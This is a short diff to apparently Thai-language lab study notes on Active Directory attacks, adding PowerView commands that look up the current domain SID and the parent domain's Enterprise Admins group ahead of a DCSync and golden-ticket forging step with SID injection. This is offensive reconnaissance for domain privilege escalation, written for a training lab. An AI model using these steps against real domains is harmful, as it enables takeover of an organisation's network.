@@ -26,6 +26,18 @@
 ###  **Step 1**
 - ทำ [[DCSync]] ก่อน
 
+
+**หา SID ของ domain ปัจจุบัน:**
+```powershell
+Get-DomainSID
+```
+
+**หา SID ของกลุ่ม Enterprise Admins (ต้องระบุ domain แม่):**
+```powershell
+Get-DomainGroupMember -Identity "Enterprise Admins" -Domain moneycorp.local
+```
+
+
 ###  **Step 2**
 ```powershell
 # Step 2 - Forge Golden Ticket + ยัด EA SID เข้าไป
